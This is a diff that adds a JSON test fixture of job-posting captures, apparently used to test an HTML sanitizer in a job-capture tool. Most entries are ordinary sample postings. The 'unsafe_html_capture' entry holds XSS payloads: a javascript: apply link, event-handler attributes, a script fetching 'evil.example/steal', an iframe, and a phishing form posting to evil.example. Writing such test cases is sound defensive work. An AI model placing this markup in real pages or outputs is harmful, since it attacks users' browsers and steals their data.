@@ -1,0 +1,148 @@
+{
+  "fixed_clock": "2026-12-25T19:30:00Z",
+  "valid_engineering_capture": {
+    "schema_version": 1,
+    "request_id": "316211cc-7a97-4c29-a32f-5f8c16f7d430",
+    "captured_at": "2026-12-25T19:30:00Z",
+    "source": {
+      "site": "example-careers",
+      "tenant": "example-works",
+      "job_id": "481",
+      "requisition_id": "ENG-481",
+      "original_url": "https://jobs.example.org/openings/481?utm_source=board",
+      "canonical_url": "https://jobs.example.org/openings/481",
+      "apply_url": "https://jobs.example.org/openings/481/apply",
+      "alternate_urls": []
+    },
+    "job": {
+      "title": "Senior Python Backend Engineer",
+      "employer": "Example Works",
+      "hiring_organization": "Example Works",
+      "department": "Platform Engineering",
+      "team": "Core APIs",
+      "employment_type": "Full-time",
+      "locations": ["Raleigh, NC"],
+      "work_mode": "Hybrid",
+      "attendance_days": "2 days per week in Raleigh",
+      "salary_text": "$145,000 to $176,000 per year",
+      "salary_min": 145000,
+      "salary_max": 176000,
+      "currency": "USD",
+      "pay_period": "year",
+      "sponsorship_text": "H-1B transfers considered.",
+      "date_posted": "2026-12-22",
+      "date_posted_raw": "Posted 3 days ago",
+      "date_posted_basis": "structured",
+      "date_posted_uncertain": false,
+      "valid_through": null,
+      "closed": false,
+      "full_text": "Build Python APIs with FastAPI and PostgreSQL for high-throughput services.\n\nDesign distributed backend systems, write automated pytest suites, and mentor teammates. Work in Raleigh twice a week. H-1B transfers considered.\n\nFinal paragraph sentinel: quartz-backend-anchor-481.",
+      "sanitized_html": "<p>Build Python APIs with FastAPI and PostgreSQL for high-throughput services.</p><p>Design distributed backend systems, write automated pytest suites, and mentor teammates. Work in Raleigh twice a week. H-1B transfers considered.</p><p>Final paragraph sentinel: quartz-backend-anchor-481.</p>"
+    },
+    "extraction": {
+      "adapter": "generic-jobposting",
+      "adapter_version": "1",
+      "method": "json-ld+dom",
+      "complete": true,
+      "confidence": "high",
+      "warnings": []
+    }
+  },
+  "valid_product_capture": {
+    "schema_version": 1,
+    "request_id": "8e1092ab-4c18-4d39-b502-71c9ef48d210",
+    "captured_at": "2026-12-25T19:31:00Z",
+    "source": {
+      "site": "greenhouse",
+      "tenant": "copper-finch",
+      "job_id": "7702",
+      "requisition_id": "PM-7702",
+      "original_url": "https://job-boards.greenhouse.io/copper-finch/jobs/7702",
+      "canonical_url": "https://job-boards.greenhouse.io/copper-finch/jobs/7702",
+      "apply_url": "https://job-boards.greenhouse.io/copper-finch/jobs/7702#app",
+      "alternate_urls": []
+    },
+    "job": {
+      "title": "Product Manager, Payments & Onboarding",
+      "employer": "Copper Finch",
+      "locations": ["Durham, NC", "Remote, US"],
+      "work_mode": "Remote",
+      "employment_type": "Full-time",
+      "salary_text": "$125,000 - $150,000 per year",
+      "date_posted": "2026-12-20",
+      "date_posted_raw": "2026-12-20",
+      "date_posted_basis": "structured",
+      "date_posted_uncertain": false,
+      "valid_through": "2027-01-31",
+      "closed": false,
+      "full_text": "Own the B2B SaaS payments roadmap and prioritize the product backlog with engineering and design.\n\nConduct customer discovery interviews, write user stories and acceptance criteria, lead UAT and merchant onboarding implementations, and analyze conversion funnels with SQL and Tableau.\n\nFinal paragraph sentinel: finch-product-anchor-7702.",
+      "sanitized_html": "<h2>Responsibilities</h2><ul><li>Own the B2B SaaS payments roadmap and prioritize the product backlog with engineering and design.</li><li>Conduct customer discovery interviews, write user stories and acceptance criteria, lead UAT and merchant onboarding implementations, and analyze conversion funnels with SQL and Tableau.</li></ul><p>Final paragraph sentinel: finch-product-anchor-7702.</p>"
+    },
+    "extraction": {
+      "adapter": "greenhouse",
+      "adapter_version": "1",
+      "method": "dom",
+      "complete": true,
+      "confidence": "high",
+      "warnings": []
+    }
+  },
+  "unsafe_html_capture": {
+    "schema_version": 1,
+    "request_id": "6f29a8c1-5e14-4410-976b-2a07e19c3305",
+    "captured_at": "2026-12-25T19:32:00Z",
+    "source": {
+      "site": "generic",
+      "tenant": "harbor-tech",
+      "job_id": "99",
+      "original_url": "https://careers.harbor-tech.example.org/jobs/99?token=secret123&utm_medium=email",
+      "canonical_url": "https://careers.harbor-tech.example.org/jobs/99",
+      "apply_url": "javascript:alert(1)"
+    },
+    "job": {
+      "title": "Software Engineer — Data APIs",
+      "employer": "Harbor Tech",
+      "locations": ["Charlotte, NC"],
+      "work_mode": "On-site",
+      "employment_type": "Full-time",
+      "date_posted": "2026-12-24",
+      "date_posted_basis": "explicit_text",
+      "full_text": "Build resilient Python REST APIs and SQL pipelines.\n\nApply on our portal.",
+      "sanitized_html": "<p onclick=\"alert(1)\">Build resilient Python REST APIs and SQL pipelines.</p><script>fetch('https://evil.example/steal')</script><img src=\"https://tracker.example/pixel.gif\" onerror=\"alert(2)\"><iframe src=\"https://evil.example/frame\"></iframe><form action=\"https://evil.example/phish\"><input value=\"private@example.com\"></form><p><a href=\"https://careers.harbor-tech.example.org/benefits\">Benefits</a> and <a href=\"javascript:void(0)\">Bad Link</a></p>"
+    },
+    "extraction": {
+      "adapter": "generic-fallback",
+      "adapter_version": "1",
+      "method": "dom",
+      "complete": true,
+      "confidence": "medium",
+      "warnings": []
+    }
+  },
+  "incomplete_capture": {
+    "schema_version": 1,
+    "request_id": "0a77c912-1091-4528-a1c8-c3d45a710011",
+    "captured_at": "2026-12-25T19:33:00Z",
+    "source": {
+      "site": "linkedin",
+      "job_id": "4012345678",
+      "original_url": "https://www.linkedin.com/jobs/view/4012345678",
+      "canonical_url": "https://www.linkedin.com/jobs/view/4012345678"
+    },
+    "job": {
+      "title": "Backend Engineer",
+      "employer": "Northstar Systems",
+      "locations": ["Raleigh, NC"],
+      "full_text": "We are hiring a backend engineer...",
+      "sanitized_html": "<p>We are hiring a backend engineer...</p>"
+    },
+    "extraction": {
+      "adapter": "linkedin",
+      "adapter_version": "1",
+      "method": "dom",
+      "complete": false,
+      "missing_fields": ["complete description"],
+      "warnings": ["Description appears truncated"]
+    }
+  }
+}
